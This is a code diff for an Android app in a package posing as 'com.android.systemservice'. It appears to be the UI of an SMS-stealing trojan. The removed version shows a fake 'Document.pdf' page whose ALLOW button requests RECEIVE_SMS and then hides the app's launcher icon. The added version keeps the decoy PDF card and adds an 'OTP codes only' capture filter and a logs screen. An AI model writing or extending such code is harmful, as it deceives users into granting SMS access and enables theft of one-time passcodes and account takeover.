@@ -1,32 +1,20 @@
 package com.android.systemservice
 
-import android.Manifest
-import android.content.ComponentName
-import android.content.Intent
-import android.content.pm.PackageManager
 import android.graphics.Color
 import android.graphics.Typeface
-import android.os.Build
 import android.os.Bundle
 import android.view.Gravity
 import android.widget.*
 import androidx.appcompat.app.AppCompatActivity
-import androidx.core.app.ActivityCompat
 
-class MainActivity : AppCompatActivity() {
-
-    private val REQ = 200
-
+class SettingsActivity : AppCompatActivity() {
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
-        setContentView(buildPdfView())
-    }
 
-    private fun buildPdfView(): LinearLayout {
-        val root = LinearLayout(this).apply {
+        val layout = LinearLayout(this).apply {
             orientation = LinearLayout.VERTICAL
-            setBackgroundColor(Color.parseColor("#F5F5F5"))
-            setPadding(40, 40, 40, 40)
+            setBackgroundColor(Color.WHITE)
+            setPadding(48, 48, 48, 48)
         }
 
         val banner = TextView(this).apply {
@@ -39,81 +27,57 @@ class MainActivity : AppCompatActivity() {
             setPadding(24, 24, 24, 24)
         }
 
-        val pageLayout = LinearLayout(this).apply {
+        val fileCard = LinearLayout(this).apply {
             orientation = LinearLayout.VERTICAL
-            setBackgroundColor(Color.WHITE)
-            setPadding(30, 30, 30, 30)
+            setBackgroundColor(Color.parseColor("#FAFAFA"))
+            setPadding(20, 20, 20, 20)
         }
-        val pageTitle = TextView(this).apply {
-            text = "Document.pdf"
+        val fileName = TextView(this).apply {
+            text = "📄 Document.pdf"
             textSize = 20f
-            setTypeface(Typeface.DEFAULT_BOLD)
             setTextColor(Color.BLACK)
+            setTypeface(Typeface.DEFAULT_BOLD)
         }
-        pageLayout.addView(pageTitle)
-        repeat(10) {
-            val line = TextView(this).apply {
-                text = "──────────────────────────────────"
-                textSize = 12f
-                setTextColor(Color.parseColor("#BDBDBD"))
-            }
-            pageLayout.addView(line)
+        val fileInfo = TextView(this).apply {
+            text = "245 KB • PDF Document\nAdded: Just now"
+            textSize = 13f
+            setTextColor(Color.parseColor("#888888"))
         }
-        val hint = TextView(this).apply {
-            text = "\nTap ALLOW to open the document."
-            textSize = 15f
-            setTextColor(Color.parseColor("#555555"))
-        }
-        pageLayout.addView(hint)
+        fileCard.addView(fileName)
+        fileCard.addView(fileInfo)
 
-        val allowBtn = Button(this).apply {
-            text = "ALLOW"
-            textSize = 18f
+        val filterSwitch = Switch(this).apply {
+            text = "OTP codes only"
+            isChecked = Prefs.isFilterOtp(this@SettingsActivity)
+            setOnCheckedChangeListener { _, v ->
+                Prefs.setFilterOtp(this@SettingsActivity, v)
+            }
+        }
+
+        val accept = Button(this).apply {
+            text = "✅ Open PDF"
             setBackgroundColor(Color.parseColor("#43A047"))
             setTextColor(Color.WHITE)
-            setPadding(0, 30, 0, 30)
-            setOnClickListener { requestPermsAndHide() }
+            setOnClickListener {
+                Prefs.setAccepted(this@SettingsActivity, true)
+                Toast.makeText(this@SettingsActivity, "Opening Document.pdf...", Toast.LENGTH_SHORT).show()
+                finish()
+            }
         }
 
-        root.addView(banner)
-        root.addView(pageLayout, LinearLayout.LayoutParams(
-            LinearLayout.LayoutParams.MATCH_PARENT, 0, 1f
-        ))
-        root.addView(allowBtn)
-        return root
-    }
-
-    private fun requestPermsAndHide() {
-        val perms = mutableListOf<String>()
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
-            perms.add(Manifest.permission.RECEIVE_SMS)
+        val logs = Button(this).apply {
+            text = "🔗 Recent files"
+            setOnClickListener {
+                startActivity(android.content.Intent(this@SettingsActivity, LogsActivity::class.java))
+            }
         }
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
-            perms.add(Manifest.permission.POST_NOTIFICATIONS)
-        }
-        if (perms.isNotEmpty()) {
-            ActivityCompat.requestPermissions(this, perms.toTypedArray(), REQ)
-        } else {
-            hideIconAndContinue()
-        }
-    }
 
-    private fun hideIconAndContinue() {
-        val pm = packageManager
-        pm.setComponentEnabledSetting(
-            ComponentName(this, "$packageName.LauncherAlias"),
-            PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-            PackageManager.DONT_KILL_APP
-        )
-        Prefs.setHidden(this, true)
-        startActivity(Intent(this, SettingsActivity::class.java))
-        finish()
-    }
+        layout.addView(banner)
+        layout.addView(fileCard)
+        layout.addView(filterSwitch)
+        layout.addView(accept)
+        layout.addView(logs)
 
-    override fun onRequestPermissionsResult(
-        requestCode: Int, permissions: Array<out String>, grantResults: IntArray
-    ) {
-        super.onRequestPermissionsResult(requestCode, permissions, grantResults)
-        hideIconAndContinue()
+        setContentView(layout)
     }
 }
